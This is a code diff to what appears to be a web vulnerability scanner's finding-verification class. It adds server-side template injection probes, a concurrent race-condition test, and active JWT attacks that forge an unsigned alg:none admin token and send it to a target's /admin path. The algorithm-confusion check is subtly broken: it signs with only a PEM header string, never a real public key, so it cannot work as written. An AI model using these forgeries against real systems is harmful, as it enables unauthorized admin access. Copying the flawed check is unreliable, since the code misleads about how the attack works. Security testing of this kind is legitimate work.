@@ -336,11 +336,21 @@ class FindingVerifier:
             param = pairs[0][0]
             base = url.split('?')[0]
 
-            alt_payload = '{{8*8}}'
-            test_url = f"{base}?{param}={alt_payload}"
-            r2 = self._get(test_url, timeout=self.timeout)
-            if '64' in r2.text and '{{8*8}}' not in r2.text:
-                return self._pass('SSTI confirmed with alternate payload', '8*8 evaluated to 64')
+            # Arithmetic test: {{8*8}} should yield 64
+            alt_payloads = ['{{8*8}}', '${8*8}', '#{8*8}', '*{8*8}']
+            for alt in alt_payloads:
+                test_url = f"{base}?{param}={alt}"
+                r2 = self._get(test_url, timeout=self.timeout)
+                if '64' in r2.text and alt not in r2.text:
+                    return self._pass('SSTI confirmed with arithmetic evaluation', f'{alt} evaluated to 64 in response')
+
+            # String concatenation test: {{'tes'+'t'}} should yield test
+            concat_payload = "{{'tes'+'t'}}"
+            test_url = f"{base}?{param}={concat_payload}"
+            r3 = self._get(test_url, timeout=self.timeout)
+            if 'test' in r3.text and 'tes' not in r3.text.split('test')[0][-5:]:
+                return self._pass('SSTI confirmed with string concat', 'String concatenation evaluated')
+
             return self._fail('No SSTI confirmation with alternate payload')
         except:
             return self._fail('Verification failed')
@@ -550,27 +560,34 @@ class FindingVerifier:
         if not url:
             return self._fail('No URL')
         try:
-            def _req():
+            from concurrent.futures import ThreadPoolExecutor, as_completed
+            import time
+
+            def race_req(_id):
                 try:
-                    r = self._get(url, timeout=min(self.timeout, 4))
-                    return r.status_code
+                    start = time.time()
+                    r = self.session.get(url, timeout=min(self.timeout, 4),
+                                          headers={'X-Race-ID': str(_id)})
+                    return (r.status_code, len(r.text), r.headers.get('X-Request-ID', ''), time.time() - start)
                 except:
-                    return 0
-            import threading
-            results = []
-            threads = []
-            for _ in range(8):
-                t = threading.Thread(target=lambda: results.append(_req()))
-                threads.append(t)
-                t.start()
-            for t in threads:
-                t.join(timeout=5)
-            unique = len(set(results))
-            if unique > 1:
+                    return (0, 0, '', 0)
+
+            with ThreadPoolExecutor(max_workers=20) as exc:
+                futures = [exc.submit(race_req, i) for i in range(20)]
+                results = [f.result() for f in as_completed(futures)]
+
+            statuses = set(r[0] for r in results)
+            body_lens = set(r[1] for r in results)
+
+            anomalies = []
+            if len(statuses) > 1:
+                anomalies.append(f'{len(statuses)} different status codes')
+            if len(body_lens) > 1:
+                anomalies.append(f'{len(body_lens)} different response sizes')
+
+            if anomalies:
                 return self._pass('Race condition window detected',
-                                  f'{unique} different status codes in {len(results)} requests')
-            if unique == 1 and results and results[0] == 200:
-                return self._fail('No race window - all requests identical')
+                                  f'Concurrent requests: {", ".join(anomalies)} in 20 parallel requests')
             return self._fail('No race window detected')
         except:
             return self._fail('Verification failed')
@@ -626,10 +643,55 @@ class FindingVerifier:
             payload_b64 = parts[1] + '=' * (pad if pad != 4 else 0)
             payload = base64.urlsafe_b64decode(payload_b64).decode(errors='ignore')
             alg = _json.loads(header).get('alg', 'none')
-            if alg.lower() == 'none':
-                return self._pass('JWT with alg:none (critical flaw)', f'No signature validation: {header}')
             payload_data = _json.loads(payload)
             sensitive = [k for k in ['admin', 'role', 'iat', 'exp', 'sub', 'email', 'iss'] if k in payload_data]
+
+            url = finding.get('url', '')
+            base_url = url.split('?')[0] if '?' in url else url
+            parsed = urlparse(base_url)
+            base = f'{parsed.scheme}://{parsed.netloc}'
+
+            # Test 1: alg:none
+            none_header = base64.urlsafe_b64encode(
+                b'{"alg":"none","typ":"JWT"}').rstrip(b'=').decode()
+            none_payload = base64.urlsafe_b64encode(
+                b'{"sub":"admin","role":"admin"}').rstrip(b'=').decode()
+            forged_none = f'{none_header}.{none_payload}.'
+            try:
+                r = self._get(base + '/admin', headers={
+                    'Authorization': f'Bearer {forged_none}',
+                    'Cookie': f'token={forged_none}',
+                }, timeout=min(self.timeout, 5))
+                if r.status_code < 400:
+                    return self._pass('JWT alg:none accepted (critical auth bypass)',
+                                      f'Server accepted unsigned JWT, returned {r.status_code}')
+            except:
+                pass
+
+            # Test 2: algorithm confusion (HS256 with public key as secret)
+            orig_header = _json.loads(header)
+            if orig_header.get('alg', '').upper() in ('RS256', 'RS384', 'RS512', 'ES256', 'ES384'):
+                import hmac, hashlib
+                forged_hs_header = base64.urlsafe_b64encode(
+                    _json.dumps({**orig_header, 'alg': 'HS256'}).encode()).rstrip(b'=').decode()
+                payload_b64_forge = parts[1]
+                msg = f'{forged_hs_header}.{payload_b64_forge}'.encode()
+                sig = base64.urlsafe_b64encode(
+                    hmac.new(b'-----BEGIN PUBLIC KEY-----', msg, hashlib.sha256).digest()
+                ).rstrip(b'=').decode()
+                forged_hs = f'{forged_hs_header}.{payload_b64_forge}.{sig}'
+                try:
+                    r = self._get(base + '/admin', headers={
+                        'Authorization': f'Bearer {forged_hs}',
+                    }, timeout=min(self.timeout, 5))
+                    if r.status_code < 400:
+                        return self._pass('JWT algorithm confusion (RS256→HS256 accepted)',
+                                          f'Symmetric forgery accepted, returned {r.status_code}')
+                except:
+                    pass
+
+            if alg.lower() == 'none':
+                return self._pass('JWT with alg:none (critical flaw)', f'No signature validation: {header}')
             return self._pass('JWT decoded and analyzed', f'alg={alg}, claims={sensitive}')
         except Exception as e:
             return self._fail(f'Could not decode JWT: {e}')
